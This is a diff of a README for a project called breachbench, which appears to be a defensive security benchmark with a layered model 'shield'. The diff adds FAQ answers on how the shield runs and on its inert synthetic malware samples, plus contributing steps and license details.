+Package metadata and a Trusted Publishing workflow exist, but the name is not currently published on PyPI. Install from a clone as in [Quick Start](#quick-start).
 
----
+**Does the shield call the model twice?**  
+No. L1 and L2 run before the model; L3 inspects the single response. `compare-shield` is two full eval passes (unshielded then shielded).
 
-## License & Ethics
+**Are the malware samples live payloads?**  
+No. `data/` and `samples/` are synthetic, inert fixtures. See [ETHICS.md](ETHICS.md).
 
-Released under the [MIT License](LICENSE) — Copyright (c) 2026 Tanushree Umathe. See [ETHICS.md](ETHICS.md) for defensive usage and multi-machine authorization policies.
+## Contributing
+
+There is no `CONTRIBUTING.md` yet. Useful starting points:
+
+1. Fork and branch from `main`.
+2. Install with `pip install -e ".[dev]"`.
+3. Add tests in `tests/test_breachbench.py` for new scanners, shield behavior, or CLI flags.
+4. Run `python -m unittest discover -s tests` and `pytest -v`.
+5. Follow [ETHICS.md](ETHICS.md): defensive use only, explicit authorization for any remote host.
+6. Open a pull request against `https://github.com/tu2090-ops/breachbench`.
+
+Issues: [github.com/tu2090-ops/breachbench/issues](https://github.com/tu2090-ops/breachbench/issues). Changelog: [CHANGELOG.md](CHANGELOG.md).
+
+## License
+
+[MIT License](LICENSE) — Copyright (c) 2026 Tanushree Umathe.
